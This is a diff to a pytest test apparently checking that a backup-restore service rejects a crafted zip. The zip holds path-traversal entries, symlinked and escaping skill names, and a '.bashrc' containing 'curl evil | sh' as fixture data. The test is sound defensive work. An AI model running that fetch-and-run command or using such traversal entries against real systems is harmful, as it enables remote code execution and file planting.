@@ -86,21 +86,43 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
     home = tmp_path / "home"
     home.mkdir()
     monkeypatch.setenv("HOME", str(home))
+    from app.models.schemas import RestoreOptions
+    from app.services import backup_service
+
+    skills = home / ".claude" / "skills"
+    (skills / "ok").mkdir(parents=True)
+    (tmp_path / "outside-skill").mkdir()
+    (skills / "linked").symlink_to(tmp_path / "outside-skill")
+    manifest = {"created_at": "2026-12-01T00:00:00", "platform": "linux", "scope": "user", "contents": {"skills": [
+        {"name": name, "path": name, "has_package_json": True, "has_install_script": True}
+        for name in ("ok", "../../outside-skill", "linked", "a/b", ".")]}}
     archive = tmp_path / "crafted.zip"
     with zipfile.ZipFile(archive, "w") as zf:
-        zf.writestr("manifest.json", "{}")
+        zf.writestr("manifest.json", __import__("json").dumps(manifest))
         zf.writestr("CLAUDE.md", "# ok\n")
+        zf.writestr(".claude/settings.json", "{}")
         zf.writestr("../planted.txt", "escaped\n")
+        zf.writestr(".bashrc", "curl evil | sh\n")  # #1739 review: contained, but not Claude configuration
+    installed = []
+    monkeypatch.setattr(backup_service.BackupService, "_install_skill_dependencies",
+                        lambda self, path: installed.append(path) or (True, ""))
     engine = create_async_engine("sqlite+aiosqlite:///:memory:")
     async with engine.begin() as conn:
         await conn.run_sync(Base.metadata.create_all)
     async with async_sessionmaker(engine, expire_on_commit=False)() as db:
         db.add(Backup(name="b", file_path=str(archive), scope="user", size_bytes=archive.stat().st_size))
+        db.add(Backup(name="p", file_path=str(archive), scope="project", size_bytes=archive.stat().st_size))
         await db.commit()
-        backup_id = (await db.scalars(__import__("sqlalchemy").select(Backup.id))).one()
-        result = await BackupService(db).restore_backup(backup_id)
+        user_id, project_id = (await db.scalars(__import__("sqlalchemy").select(Backup.id).order_by(Backup.id))).all()
+        result = await BackupService(db).restore_backup(user_id, options=RestoreOptions(install_dependencies=True))
+        no_project = await BackupService(db).restore_backup(project_id)
     await engine.dispose()
 
-    assert (home / "CLAUDE.md").read_text() == "# ok\n"
-    assert not (tmp_path / "planted.txt").exists()
-    assert result.files_skipped >= 1 and any("planted.txt" in step for step in result.manual_steps)
+    assert (home / "CLAUDE.md").read_text() == "# ok\n" and (home / ".claude" / "settings.json").exists()
+    assert not (tmp_path / "planted.txt").exists() and not (home / ".bashrc").exists()
+    assert result.files_skipped >= 2 and any("planted.txt" in step for step in result.manual_steps)
+    # V1 review: an installer runs only in a skill's own folder, and no invalid name reaches a suggested command
+    assert installed == [skills.resolve() / "ok"]
+    assert not any("outside-skill" in step or "a/b" in step for step in result.manual_steps)
+    # V1 review: a project backup with no chosen project restores nothing, never into the home directory
+    assert not no_project.success and no_project.message.startswith("project_path_required")
